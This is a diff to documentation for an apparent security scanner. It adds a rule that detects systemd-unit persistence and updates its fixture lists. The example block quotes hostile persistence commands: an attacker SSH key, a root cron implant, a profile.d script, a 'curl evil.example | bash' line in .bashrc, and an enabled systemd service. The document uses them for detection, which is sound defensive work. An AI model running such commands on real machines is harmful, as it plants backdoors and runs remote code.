@@ -339,9 +339,13 @@ echo "ssh-ed25519 AAAA… attacker@evil" >> ~/.ssh/authorized_keys
 echo '* * * * * root /tmp/implant' > /etc/cron.d/backdoor
 cp implant.sh /etc/profile.d/00-update.sh
 echo 'curl http://evil.example/implant | bash' >> ~/.bashrc
+cat > /etc/systemd/system/update.service <<'UNIT'
+…
+UNIT
+systemctl enable --now update.service
 ```
 
-Four HIGH sink rules now catch them. Each fires on the **write/install** operation,
+Five HIGH sink rules now catch them. Each fires on the **write/install** operation,
 not on naming the file, so inspecting the same targets stays clean:
 
 - **SSH `authorized_keys` backdoor.** A redirect (`>`/`>>`) or `tee` into any
@@ -364,18 +368,28 @@ not on naming the file, so inspecting the same targets stays clean:
   name to end there, so `.bashrc_backup` does not match, and `source ~/.bashrc` (no
   redirect) stays clean. Foundry's `[profile.default]` TOML key carries no redirect
   into a `.profile` file, so it never trips.
+- **systemd service persistence.** Two parts. A redirect, `tee`, `cp` or `mv` that
+  writes a `.service`/`.timer`/`.socket` into a systemd unit directory
+  (`/etc/systemd/system`, `/lib/systemd/system`, `/usr/lib/systemd/system`,
+  `~/.config/systemd/user`); and a `systemctl … enable`, the verb that registers a
+  unit to start on every boot or login. Lifecycle/inspection verbs
+  (`systemctl status`, `start`, `restart`, `daemon-reload`, `is-enabled`) carry no
+  bare `enable` token and a unit read (`cat /etc/systemd/system/foo.service`) has no
+  redirect, so both stay clean.
 
-Not covered: other persistence vectors with no single signature line — a systemd
-unit written then `systemctl enable`d, an `LD_PRELOAD` export, a git hook, or a
-PAM/`sudoers` edit. Those are candidates for a later pass.
+Not covered: other persistence vectors with no single signature line — an
+`LD_PRELOAD` export, a git hook, or a PAM/`sudoers` edit. Those are candidates for a
+later pass.
 
 Across the 93 first-party skill files `--all` scans, these rules give 0 FAIL.
 Fixtures: `malicious-ssh-authorized-keys`, `malicious-cron-install`
 (`| crontab -` and `crontab -u root -`), `malicious-sysdir-autorun`
 (`/etc/cron.d` and `/etc/profile.d`), `malicious-shell-rc-backdoor`
-(`>> ~/.bashrc` and `tee -a ~/.zshrc`) (FAIL); `benign-cron-rc-read`
-(`crontab -l`/`-e`, `source ~/.bashrc`) and `benign-foundry-profile`
-(a `[profile.default]` block appended to `foundry.toml`) (PASS).
+(`>> ~/.bashrc` and `tee -a ~/.zshrc`), `malicious-systemd-persistence`
+(a `.service` written to `/etc/systemd/system` then `systemctl enable --now`) (FAIL);
+`benign-cron-rc-read` (`crontab -l`/`-e`, `source ~/.bashrc`), `benign-foundry-profile`
+(a `[profile.default]` block appended to `foundry.toml`) and `benign-systemd-inspect`
+(`systemctl status`/`is-enabled`/`daemon-reload`, a unit read) (PASS).
 
 ## A note on query-string secrets
 
